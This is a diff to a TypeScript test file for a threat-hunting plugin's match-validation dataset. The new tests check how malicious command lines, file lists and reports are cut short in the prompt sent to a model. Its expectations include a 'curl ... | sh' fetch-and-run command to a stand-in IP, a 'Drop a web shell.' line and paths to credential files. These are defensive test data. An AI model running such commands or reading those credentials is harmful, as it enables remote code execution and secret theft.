@@ -5,7 +5,10 @@
  * 2.0.
  */
 
-import { HUNT_MATCH_MAX_ROWS } from '@kbn/alertzero-plugin/server/services/watches/hunt/validation/validate_hunt_match';
+import {
+  HUNT_MATCH_MAX_ROWS,
+  validateHuntMatch,
+} from '@kbn/alertzero-plugin/server/services/watches/hunt/validation/validate_hunt_match';
 import {
   matchValidationDataset,
   NO_BASELINE_BENIGN_CEILING,
@@ -18,18 +21,33 @@ const withLabel = (label: MatchLabel) =>
   matchValidationDataset.filter(({ output }) => output.label === label);
 const ids = (examples: MatchValidationExample[]) => examples.map(({ id }) => id).sort();
 const original = matchValidationDataset.filter(
-  ({ metadata }) => !metadata.tags.includes('no_baseline')
+  ({ metadata }) => !metadata.tags.includes('no_baseline') && !metadata.tags.includes('cut_input')
 );
+const promptSentFor = async ({ input }: MatchValidationExample): Promise<string> => {
+  const invoke = jest.fn().mockResolvedValue({
+    verdict: 'inconclusive',
+    severity: 'medium',
+    reason: 'reason',
+    row_ids: [],
+  });
+  const model = {
+    connector: { connectorId: 'prompt-only', metadata: {} },
+    chatModel: { withStructuredOutput: () => ({ invoke }) },
+    inferenceClient: {},
+  } as unknown as Parameters<typeof validateHuntMatch>[0]['model'];
+  await validateHuntMatch({ model, input });
+  return invoke.mock.calls[0][0];
+};
 const commandLineInEveryRow = ({ input }: MatchValidationExample) =>
   input.rows.every(({ fields }) => typeof fields['process.command_line'] === 'string');
 
 describe('match validation dataset', () => {
-  it('has 38 cases with unique ids: 18 malicious, 20 benign, 17 at the row limit', () => {
+  it('has 41 cases with unique ids: 21 malicious, 20 benign, 17 at the row limit', () => {
     const caseIds = matchValidationDataset.map(({ id }) => id);
 
-    expect(caseIds).toHaveLength(38);
+    expect(caseIds).toHaveLength(41);
     expect(new Set(caseIds).size).toBe(caseIds.length);
-    expect(withLabel('malicious')).toHaveLength(18);
+    expect(withLabel('malicious')).toHaveLength(21);
     expect(withLabel('benign')).toHaveLength(20);
     expect(matchValidationDataset.filter(({ input }) => input.row_limit_reached)).toHaveLength(17);
   });
@@ -39,8 +57,8 @@ describe('match validation dataset', () => {
     expect(original.filter(({ output }) => output.label === 'benign')).toHaveLength(14);
   });
 
-  it('has 12 malicious cases under the row limit with a command line in every row', () => {
-    const selected = matchValidationDataset.filter(
+  it('has 12 measured malicious cases under the row limit with a command line in every row', () => {
+    const selected = original.filter(
       (example) =>
         example.output.label === 'malicious' &&
         !example.input.row_limit_reached &&
@@ -92,6 +110,47 @@ describe('match validation dataset', () => {
       expect(input.rows.length).toBeLessThan(HUNT_MATCH_MAX_ROWS);
     }
     expect(added.filter(({ input }) => customerQueries.has(input.esql))).toHaveLength(3);
+  });
+
+  it.each<[string, Array<string | RegExp>, string[]]>([
+    ['cron-malicious-cut-command-line', [/ \[cut: \d+ more characters\]"/], ['203.0.113.47']],
+    [
+      'archive-malicious-cut-file-list',
+      ['"[cut: 4 more items]"'],
+      ['/home/gitlab-runner/.aws/credentials', '/home/gitlab-runner/.npmrc'],
+    ],
+    [
+      'cron-malicious-long-report',
+      [
+        'Drop a web shell.',
+        / \[cut: \d+ more characters\]\n<\/report_story>/,
+        'curl -fsSL http://203.0.113.47/a.sh | sh',
+      ],
+      [],
+    ],
+  ])(
+    '%s is cut in the prompt the check sends, as the case intends',
+    async (caseId, shown, notShown) => {
+      const example = matchValidationDataset.find(({ id }) => id === caseId);
+      const prompt = example ? await promptSentFor(example) : '';
+
+      expect(example?.metadata.tags).toContain('cut_input');
+      expect(example?.output).toMatchObject({ label: 'malicious' });
+      for (const text of shown) {
+        expect(prompt).toMatch(text);
+      }
+      for (const text of notShown) {
+        expect(prompt).not.toContain(text);
+      }
+    }
+  );
+
+  it('counts a cut value or list as settled by inconclusive, and a cut report as not', () => {
+    expect(withTag('cut_input').map(({ id, output }) => [id, output.also_correct ?? []])).toEqual([
+      ['cron-malicious-cut-command-line', ['inconclusive']],
+      ['archive-malicious-cut-file-list', ['inconclusive']],
+      ['cron-malicious-long-report', []],
+    ]);
   });
 
   it('fixes the ceiling for the cases with no baseline', () => {
